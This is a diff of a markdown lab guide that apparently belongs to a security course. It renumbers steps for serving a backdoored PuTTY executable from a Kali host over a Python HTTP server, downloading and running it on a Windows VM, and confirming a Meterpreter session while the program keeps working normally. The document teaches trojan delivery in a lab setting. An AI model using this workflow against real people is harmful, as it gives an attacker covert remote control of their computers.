@@ -365,29 +365,28 @@ python3 -m http.server 8000
 
 * In Windows VM browser type:
 ```
-(http://10.0.17.25:8000/puttyX.exe)
+http://10.0.17.25:8000/puttyX.exe
 ```
 
 * Output Screenshot if the server wasn't started via `/var/www`:
 <img width="1036" height="451" alt="image" src="https://github.com/user-attachments/assets/f90934fc-4475-4845-8937-b571234178b5" />
 
+5. Execute the backdoored program on your Windows 10 VM  
 
-#### Correct Output:
+### Correct Output:
 <img width="954" height="223" alt="image" src="https://github.com/user-attachments/assets/16d58956-0679-4ebc-bd49-35dc55c92689" />
 
 * On Windows Download and Start the _special_ version of `Putty`:
 <img width="570" height="422" alt="image" src="https://github.com/user-attachments/assets/255d3030-eee2-4da1-abd8-832c3ade0b30" />
 <img width="552" height="536" alt="image" src="https://github.com/user-attachments/assets/0a0b231f-4305-4e84-b929-4e3ff82ecbb9" />
 
+
+
+
+6. Verify that a Meterpreter session is established:
 * Back on Kali, ensure the session is opened:
 <img width="764" height="450" alt="image" src="https://github.com/user-attachments/assets/42c33dc3-57c5-46c9-a6a7-9c3ea38c9fc2" />
-
-
-
-
-
-5. Execute the backdoored program on your Windows 10 VM  
-6. Verify that a Meterpreter session is established  
+ 
 7. Verify that the original program still functions normally for the end user  
 8. Kill the session and restart the listener for subsequent tasks
 
